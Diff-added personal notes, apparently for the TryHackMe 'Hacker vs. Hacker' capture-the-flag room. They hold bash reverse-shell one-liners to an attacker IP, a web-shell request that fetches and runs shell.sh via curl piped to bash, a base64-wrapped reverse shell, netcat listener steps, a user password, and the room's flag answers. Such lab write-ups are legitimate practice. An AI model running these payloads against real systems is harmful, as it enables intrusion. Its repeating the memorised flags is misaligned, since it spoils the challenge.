@@ -1,0 +1,54 @@
+THM Hacker v. Hacker: 
+-------------------------------------------------------------------------
+------------------- Attempt 1 -------------------------------------------
+
+bash -i >& /dev/tcp/10.10.3.189/9001 0>&1
+
+GET /cvs/shell.pdf.php?cmd=[curl <AttackBoxIPv4>:8000/shell.sh|bash]
+Host: <AttackBoxIPv4>
+User-Agent: Mozilla/5.0 (X11: Linux x86_64; rv:91, 0) Gecko/20100101 Firefox/91.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+DNT: 1
+Connection: close
+Upgrade-Insecure-Requests: 1
+If-Modified-Since: Thu, 07 Apr 2022 10:13:30 GMT
+If-None-Match: "d55-5dc0dbac96680-gzip"
+Cache-Control: max-age=0
+
+------- End of Attempt 1 -------------------------------------------------------------------
+--------------------------------------------------------------------------------------------
+Attempt 2: URL= https://github.com/jk911/Tryhackme-writeup/blob/main/Hacker%20vs.%20Hacker%20-%20Tryhackme.docx --------------------
+------------------------------------------------------------------------------------
+
+lachlan: thisistheway123
+
+dHY5pzmNYoETv7SUaY
+
+Web Exploitation:
+http://<AttackBoxIPv4Address>:80/cvs/shell.pdf.php?cmd=[insert_WebEncoded_ReverseShell_Here]
+1. Linux terminal kali 
+2. Establish 'nc -nlvp 4444'...
+3. su lachlan: thisistheway123
+4. sudo -l /*aka root privEsc Linux on lochlan. */
+
+www-data exploit via the above step 1. 
+
+"?cmd=echo toBase64String('bash  -i >& /dev/tcp/{AttackerIPv4Addr}/1234 0>&1') | base64 -d | bash"
+
+2. (PORT in [4444, 1234]) 
+a. use pty shell stabilize the  reverse shell.
+b. cat user.txt Flag1: Boom!
+
+/home/lachlan/.bash_history
+
+3. lachlan exploit:
+a. same as above. Run commands blank shell bc auto-cronjob $nope
+
+User.txt: thm{af7e46b68081d4025c5ce10851430617}
+Root.txt: thm{7b708e5224f666d3562647816ee2a1d4}
+
+
+
+
